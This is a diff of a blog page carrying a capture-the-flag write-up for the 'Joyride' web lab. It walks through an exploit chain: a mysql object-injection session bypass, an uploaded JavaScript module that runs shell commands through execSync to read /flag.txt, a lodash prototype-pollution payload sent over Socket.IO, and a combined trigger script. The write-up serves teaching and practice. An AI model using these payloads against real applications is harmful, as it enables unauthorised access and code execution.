@@ -40,16 +40,16 @@
     <section class="section">
       <div class="wrap content-layout">
         <article class="prose">
-<p><strong>Two flags, one stolen session, and a prototype that just would not stay clean.</strong> This is a walk through Joyride — the FundScope box from the 0xVoid labs, a hard web challenge that hands you a slick portfolio dashboard and absolutely no way in. No creds, no token, nothing. You ride the admin session with a single pair of brackets, then turn a "failed" file upload plus a chatty Socket.IO handler into remote code execution.</p>
+<p><strong>Two flags, one stolen session, and a prototype that just would not stay clean.</strong> This is a walk through Joyride, a hard web challenge from the 0xVoid labs that hands you a slick portfolio dashboard and absolutely no way in. No creds, no token, nothing. You ride the admin session with a single pair of brackets, then turn a "failed" file upload plus a chatty Socket.IO handler into remote code execution.</p>
 <p><strong>Platform:</strong> 0xVoid<br />
-<strong>Challenge:</strong> Joyride (FundScope)<br />
+<strong>Challenge:</strong> Joyride<br />
 <strong>Category:</strong> Web<br />
 <strong>Chain:</strong> session bypass → prototype pollution → RCE<br />
 <strong>Difficulty:</strong> Hard<br />
 <strong>Flags:</strong> 2<br />
 <strong>Author:</strong> 0xVOID</p>
 <p>One housekeeping note: this lab spins up a fresh instance every time, so the hostname in the screenshots changes a few times and the flag values rotate with it. I'll call them <strong>FLAG1</strong> and <strong>FLAG2</strong>; don't read too much into the exact strings in the shots.</p>
-<h2>Recon — the bundle tells on itself</h2>
+<h2>Recon: the bundle tells on itself</h2>
 <p>First move on any app like this: grab the client JavaScript and read it. The login page calls out to an API, so that API is documented <em>somewhere</em>, and "somewhere" is almost always the bundle.</p>
 <pre><code class="language-http">GET /assets/app.js</code></pre>
 <p>And there it is. The whole auth scheme and the route list, right in the open.</p>
@@ -62,7 +62,7 @@
 <li>Uploads go through a form field named <code>files</code>.</li>
 </ul>
 <p>So the app wants a token we don't have. Let's find out what happens when we lie to it.</p>
-<h2>Flag 1 — riding the session with two brackets</h2>
+<h2>Flag 1: riding the session with two brackets</h2>
 <p>The token check is a session lookup. Conceptually:</p>
 <pre><code class="language-sql">SELECT * FROM sessions WHERE token = ? ORDER BY created_at DESC LIMIT 1</code></pre>
 <p>Our <code>apiToken</code> value goes straight into that <code>?</code> bind. With a normal string it just doesn't match anything. But the shape of the rejection changes depending on what we send, and that's the whole game:</p>
@@ -72,32 +72,32 @@ GET /api/dashboard/jobs?apiToken[x]=1      -&gt; 500 Unknown column 'x'
 GET /api/dashboard/jobs?apiToken[token]=1  -&gt; 200</code></pre>
 <p>No param at all, and the middleware rejects us before it even touches the database.</p>
 <p><img alt="No token: 403 Forbidden" src="/blog/joyride-fundscope/02a-no-token.png" /></p>
-<p>Give it a plain string and now the query actually runs, finds nothing, and says so — <code>403 Session undefined</code>. Different error, different code path. The query executed.</p>
+<p>Give it a plain string and now the query actually runs, finds nothing, and says so, <code>403 Session undefined</code>. Different error, different code path. The query executed.</p>
 <p><img alt="apiToken=1: the query ran and matched nothing" src="/blog/joyride-fundscope/02b-session-undefined.png" /></p>
-<p>Now the fun one. <code>apiToken[x]=1</code>. Express parses bracket notation into an object, so <code>req.query.apiToken</code> becomes <code>{ x: "1" }</code>. That object gets handed to the <code>mysql</code> driver, which — this is the bug — serializes an object into the SQL instead of treating it as a string. So <code>x</code> gets read as a <strong>column name</strong>, there's no column <code>x</code>, and the database yells <code>Unknown column 'x'</code>.</p>
+<p>Now the fun one. <code>apiToken[x]=1</code>. Express parses bracket notation into an object, so <code>req.query.apiToken</code> becomes <code>{ x: "1" }</code>. That object gets handed to the <code>mysql</code> driver, which (this is the bug) serializes an object into the SQL instead of treating it as a string. So <code>x</code> gets read as a <strong>column name</strong>, there's no column <code>x</code>, and the database yells <code>Unknown column 'x'</code>.</p>
 <p><img alt="The bad-column oracle: Unknown column 'x'" src="/blog/joyride-fundscope/02-oracle.png" /></p>
-<p>That error is a gift — an oracle confirming the driver parses our object into the query. So what if we pick a column that <em>does</em> exist? Swap <code>x</code> for <code>token</code>. Now the object is <code>{ token: "1" }</code>, and it serializes into something like <code>token = `token` = '1'</code>. That expression collapses to a boolean per row, the column gets coerced, and the net effect is every row matches. <code>LIMIT 1</code> grabs the first session it finds — the admin's. And we're in.</p>
+<p>That error is a gift, an oracle confirming the driver parses our object into the query. So what if we pick a column that <em>does</em> exist? Swap <code>x</code> for <code>token</code>. Now the object is <code>{ token: "1" }</code>, and it serializes into something like <code>token = `token` = '1'</code>. That expression collapses to a boolean per row, the column gets coerced, and the net effect is every row matches. <code>LIMIT 1</code> grabs the first session it finds, the admin's. And we're in.</p>
 <p><img alt="The bypass lands: 200, and we're admin@brightwater" src="/blog/joyride-fundscope/03-bypass.png" /></p>
 <p><code>"user":"admin@brightwater"</code>. We rode the admin's session with two brackets and never knew a token.</p>
 <p>Holdings is behind the same check, so the same trick reads it:</p>
 <pre><code class="language-http">GET /api/holdings?apiToken[token]=1</code></pre>
-<p>Three positions come back. Two are decoys (<code>core position</code>, <code>hedge</code>). The third — the "Internal settlement account" row — has <strong>FLAG1</strong> in its <code>note</code> field.</p>
+<p>Three positions come back. Two are decoys (<code>core position</code>, <code>hedge</code>). The third, the "Internal settlement account" row, has <strong>FLAG1</strong> in its <code>note</code> field.</p>
 <p><img alt="Flag 1, tucked into a holding's note field" src="/blog/joyride-fundscope/04-flag1.png" /></p>
-<h2>Flag 2, part one — finding the door (and the lock on it)</h2>
+<h2>Flag 2, part one: finding the door (and the lock on it)</h2>
 <p>Flag 2 wants code execution, and the lead is in the admin route. <code>/api/admin/models</code> takes a <code>tenant</code> parameter. Feed it something and watch it choke:</p>
 <pre><code class="language-http">GET /api/admin/models?tenant=demo&amp;apiToken[token]=1</code></pre>
 <pre><code class="language-text">Cannot find module '/app/sql/hooks/demo.hook.js'</code></pre>
 <p><img alt="The admin route leaks a require() path built from our tenant value" src="/blog/joyride-fundscope/05-require-path.png" /></p>
 <p>Read that carefully. The server does <code>require()</code> on a path it builds from <code>tenant</code>:</p>
 <pre><code class="language-javascript">require(path.resolve('/app/sql/hooks', opts.tenant + '.hook.js'))</code></pre>
-<p>If we control <code>opts.tenant</code>, we control which file gets <code>require()</code>d. And an attacker-controlled <code>require()</code> is just RCE wearing a trench coat — <code>require</code> runs the module body on load. So we plant a <code>.js</code> file somewhere, point <code>tenant</code> at it, done.</p>
+<p>If we control <code>opts.tenant</code>, we control which file gets <code>require()</code>d. And an attacker-controlled <code>require()</code> is just RCE wearing a trench coat, <code>require</code> runs the module body on load. So we plant a <code>.js</code> file somewhere, point <code>tenant</code> at it, done.</p>
 <p>Except the direct parameter is locked, validated against <code>^[a-z0-9]{1,16}$</code>:</p>
 <pre><code class="language-text">GET /api/admin/models?tenant=../x&amp;apiToken[token]=1  -&gt; 400 invalid tenant</code></pre>
-<p><img alt="The tenant param itself is regex-locked — no traversal here" src="/blog/joyride-fundscope/05b-regex-guard.png" /></p>
+<p><img alt="The tenant param itself is regex-locked, no traversal here" src="/blog/joyride-fundscope/05b-regex-guard.png" /></p>
 <p>So the parameter we can see is a dead end. That <code>400</code> is the nudge: if we can't set <code>tenant</code> directly, we set it <em>some other way</em>. Hold that thought.</p>
-<h2>Flag 2, part two — the upload that "fails" on purpose</h2>
+<h2>Flag 2, part two: the upload that "fails" on purpose</h2>
 <p>We need our own <code>.js</code> file on disk. The app has <code>/api/import/upload</code>, so let's see how carelessly it handles that.</p>
-<p>The handler writes the file, then tries to refresh an upstream token, and in this deployment that refresh always throws. The throw triggers a <code>302</code> redirect to <code>/logout?reason=expired</code> — and because the response is already on its way out, the cleanup code that was supposed to delete the file <strong>never runs</strong>. The upload "fails," and the file stays put.</p>
+<p>The handler writes the file, then tries to refresh an upstream token, and in this deployment that refresh always throws. The throw triggers a <code>302</code> redirect to <code>/logout?reason=expired</code>, and because the response is already on its way out, the cleanup code that was supposed to delete the file <strong>never runs</strong>. The upload "fails," and the file stays put.</p>
 <p>Here's the module I uploaded. It reads the flag, cleans up the pollution after itself, and throws the output back so the server's error handler prints it:</p>
 <pre><code class="language-javascript">var out;
 try { out = require('child_process').execSync('id; hostname; echo __FLAG__; cat /flag.txt; echo __FLAG__').toString().trim(); } catch(e){ out='ERR '+e.message; }
@@ -117,24 +117,24 @@ try { delete Object.prototype.tenant; } catch(e){}
 throw new Error('LAB-RCE ' + out);
 ------rce--</code></pre>
 <p>Fire it, and you get the <code>302</code> to <code>/logout?reason=expired</code>. Looks like a failure. It isn't.</p>
-<p><img alt="The upload 302s to /logout — looks like it failed, but the file is already on disk" src="/blog/joyride-fundscope/06-upload-302.png" /></p>
+<p><img alt="The upload 302s to /logout, looks like it failed, but the file is already on disk" src="/blog/joyride-fundscope/06-upload-302.png" /></p>
 <p>How do we <em>know</em> the file stuck around? Send the exact same upload again. This time the exclusive-create write hits a file that already exists and errors with <code>EEXIST</code>, naming the full path:</p>
 <p><img alt="Re-upload: EEXIST proves the file persisted" src="/blog/joyride-fundscope/07-eexist.png" /></p>
-<p><code>EEXIST: file already exists, open '/app/.tmp/uploads/rce.hook.js'</code>. The cleanup got skipped exactly like we hoped. Our module is parked on disk. We just can't set <code>tenant</code> through the front door — so we go through the prototype.</p>
-<h2>Flag 2, part three — polluting the prototype over Socket.IO</h2>
+<p><code>EEXIST: file already exists, open '/app/.tmp/uploads/rce.hook.js'</code>. The cleanup got skipped exactly like we hoped. Our module is parked on disk. We just can't set <code>tenant</code> through the front door, so we go through the prototype.</p>
+<h2>Flag 2, part three: polluting the prototype over Socket.IO</h2>
 <p>Remember that <code>subscribe</code> event from the bundle? The handler merges our JSON into a defaults object using lodash's <code>defaultsDeep</code>:</p>
 <pre><code class="language-javascript">const merged = _.defaultsDeep({}, payload, DEFAULTS);</code></pre>
-<p>That's lodash 4.17.11, vulnerable to prototype pollution via <code>defaultsDeep</code> — CVE-2019-10744. The trick is the path: <code>__proto__</code> gets guarded, but <code>constructor.prototype</code> walks straight through. And the kicker — the Socket.IO transport never goes through the <code>apiToken</code> middleware. <strong>Polluting takes no session at all.</strong></p>
+<p>That's lodash 4.17.11, vulnerable to prototype pollution via <code>defaultsDeep</code>, CVE-2019-10744. The trick is the path: <code>__proto__</code> gets guarded, but <code>constructor.prototype</code> walks straight through. And the kicker, the Socket.IO transport never goes through the <code>apiToken</code> middleware. <strong>Polluting takes no session at all.</strong></p>
 <p>The payload:</p>
 <pre><code class="language-json">["subscribe", {"constructor":{"prototype":{"tenant":"/app/.tmp/uploads/rce"}}}]</code></pre>
-<p>Set <code>Object.prototype.tenant</code> to the path of our planted module (minus the <code>.hook.js</code> — the helper tacks that back on). After this lands, every plain object that doesn't define its own <code>tenant</code> inherits ours off the prototype chain, including the <code>opts</code> object inside <code>Db.query()</code>.</p>
+<p>Set <code>Object.prototype.tenant</code> to the path of our planted module (minus the <code>.hook.js</code>, the helper tacks that back on). After this lands, every plain object that doesn't define its own <code>tenant</code> inherits ours off the prototype chain, including the <code>opts</code> object inside <code>Db.query()</code>.</p>
 <p>The page already loads the Socket.IO client, so the cleanest way to send it is one line in the browser console:</p>
 <pre><code class="language-javascript">s = io(); s.emit('subscribe', {constructor:{prototype:{tenant:"/app/.tmp/uploads/rce"}}});</code></pre>
-<h2>Flag 2, part four — pulling the trigger</h2>
-<p>With the prototype polluted, we hit the admin route again — this time with <strong>no</strong> <code>tenant</code> parameter:</p>
+<h2>Flag 2, part four: pulling the trigger</h2>
+<p>With the prototype polluted, we hit the admin route again, this time with <strong>no</strong> <code>tenant</code> parameter:</p>
 <pre><code class="language-http">GET /api/admin/models?apiToken[token]=1</code></pre>
 <p>No own <code>tenant</code> on the request, so <code>Db.query</code>'s <code>opts</code> object reaches up the prototype chain, finds our polluted value, and <code>require()</code>s <code>/app/.tmp/uploads/rce.hook.js</code>. Our module runs: it shells out, reads <code>/flag.txt</code>, deletes <code>Object.prototype.tenant</code> so the app quietly heals, and throws the loot back through the error handler.</p>
-<p>Real talk: the instance recycled on me a couple of times mid-chain, and this last stretch — upload, pollute, trigger — has to hit the <em>same</em> live process or none of it lines up. So I did the final three moves in a single paste, same origin, no cross-tab drift:</p>
+<p>Real talk: the instance recycled on me a couple of times mid-chain, and this last stretch (upload, pollute, trigger) has to hit the <em>same</em> live process or none of it lines up. So I did the final three moves in a single paste, same origin, no cross-tab drift:</p>
 <pre><code class="language-javascript">(async () =&gt; {
   const B = "apiToken[token]=1";
   const name = "rce" + Date.now();                 // fresh name -&gt; module runs uncached
@@ -165,14 +165,14 @@ throw new Error('LAB-RCE ' + out);`;
 __FLAG__
 FLAG2
 __FLAG__</code></pre>
-<p>One honesty note: it runs as <code>uid=10001</code>, not root. Still code execution, still the flag — the container drops privileges, which is the right call by whoever built this.</p>
+<p>One honesty note: it runs as <code>uid=10001</code>, not root. Still code execution, still the flag, the container drops privileges, which is the right call by whoever built this.</p>
 <h2>The whole chain on one screen</h2>
 <p>One stolen session, one file that refuses to get cleaned up, one polluted prototype. The whole path from bundle to flag:</p>
 <p><img alt="Joyride exploit chain from client bundle to RCE" src="/blog/joyride-fundscope/joyride-chain.svg" /></p>
 <h2>Wrap-up</h2>
 <p>That's Joyride. Start to finish it's a clean chain: a leaked bundle points you at the API, a <code>mysql</code> driver that reads objects as SQL hands you the admin session, an upload that "fails" upward leaves a file on disk, and a no-auth Socket.IO handler lets you pollute your way into a <code>require()</code> you were never supposed to reach.</p>
-<p>What I liked is how every lock had a second door. The <code>tenant</code> regex looks airtight until you realize you don't need to beat it — you poison the prototype the value is read from. That pivot, from "this parameter is validated" to "so I'll set it from somewhere else entirely," is the whole challenge in miniature.</p>
-<p>The one that cost me the most time wasn't even a vuln — it was the instance recycling out from under me between steps. Lesson relearned: when your exploit is stateful, keep the whole chain on one process and one transport.</p>
+<p>What I liked is how every lock had a second door. The <code>tenant</code> regex looks airtight until you realize you don't need to beat it, you poison the prototype the value is read from. That pivot, from "this parameter is validated" to "so I'll set it from somewhere else entirely," is the whole challenge in miniature.</p>
+<p>The one that cost me the most time wasn't even a vuln, it was the instance recycling out from under me between steps. Lesson relearned: when your exploit is stateful, keep the whole chain on one process and one transport.</p>
 <p><em>0xAdham</em></p>
         </article>
         <aside class="article-aside">
